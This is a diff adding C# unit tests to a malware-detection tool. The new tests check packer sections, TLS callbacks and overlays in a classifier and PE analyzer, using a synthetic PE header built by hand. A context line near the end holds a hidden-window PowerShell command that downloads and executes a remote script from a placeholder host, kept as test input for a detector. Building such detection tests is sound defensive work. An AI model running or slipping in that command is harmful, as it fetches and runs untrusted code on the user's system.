@@ -647,6 +647,54 @@ public class ClassifierAndScriptTests : IDisposable
     }
 
     [Fact]
+    public void Classifier_DetectsPackerTlsOverlayAndSectionCountFeatures()
+    {
+        var pe = MakePe(maxEntropy: 5.2, wx: false, epOutside: false, imphash: "a", suspicious: 0, signed: true)
+            with { PackerSectionNames = new[] { "UPX1" }, HasTlsCallbacks = true, OverlaySize = 8192, SectionCount = 14 };
+        var v = HeuristicClassifier.Score(pe);
+        Assert.Contains(v.Findings, f => f.Contains("UPX1"));
+        Assert.Contains(v.Findings, f => f.Contains("TLS callback"));
+        Assert.Contains(v.Findings, f => f.Contains("overlay"));
+        Assert.Contains(v.Findings, f => f.Contains("section count"));
+        Assert.True(v.Score > 0.45, $"score {v.Score}");
+    }
+
+    [Fact]
+    public void PeAnalyzer_DetectsPackerSectionTlsCallbacksAndOverlay()
+    {
+        var data = new byte[0x2400];
+        data[0] = 0x4D; data[1] = 0x5A;
+        BitConverter.GetBytes(0x40).CopyTo(data, 0x3C);
+        data[0x40] = (byte)'P'; data[0x41] = (byte)'E';
+        BitConverter.GetBytes((ushort)0x14C).CopyTo(data, 0x44);
+        BitConverter.GetBytes((ushort)1).CopyTo(data, 0x46);
+        BitConverter.GetBytes((ushort)0xE0).CopyTo(data, 0x54);
+        var optional = 0x58;
+        BitConverter.GetBytes((ushort)0x10B).CopyTo(data, optional);
+        BitConverter.GetBytes(0x1000).CopyTo(data, optional + 16);
+        BitConverter.GetBytes(0x400000).CopyTo(data, optional + 28);
+        BitConverter.GetBytes(16).CopyTo(data, optional + 92);
+        var dirs = optional + 96;
+        BitConverter.GetBytes(0x1100).CopyTo(data, dirs + 9 * 8);
+        BitConverter.GetBytes((uint)24).CopyTo(data, dirs + 9 * 8 + 4);
+        var section = optional + 0xE0;
+        Encoding.ASCII.GetBytes("UPX1").CopyTo(data, section);
+        BitConverter.GetBytes(0x1000).CopyTo(data, section + 8);
+        BitConverter.GetBytes(0x1000).CopyTo(data, section + 12);
+        BitConverter.GetBytes(0x200).CopyTo(data, section + 16);
+        BitConverter.GetBytes(0x200).CopyTo(data, section + 20);
+        BitConverter.GetBytes(0x60000020).CopyTo(data, section + 36);
+        BitConverter.GetBytes(0x401080).CopyTo(data, 0x300 + 12);
+        BitConverter.GetBytes(0x401000).CopyTo(data, 0x280);
+
+        var pe = PeAnalyzer.Analyze(data);
+        Assert.True(pe.IsPe);
+        Assert.True(pe.HasTlsCallbacks);
+        Assert.Equal(0x2000, pe.OverlaySize);
+        Assert.Contains("UPX1", pe.PackerSectionNames);
+    }
+
+    [Fact]
     public void Script_PowerShellDownloader_IsCaught()
     {
         var ps = "powershell -nop -w hidden -c iex((New-Object Net.WebClient).DownloadString('http://x/a.ps1'))";
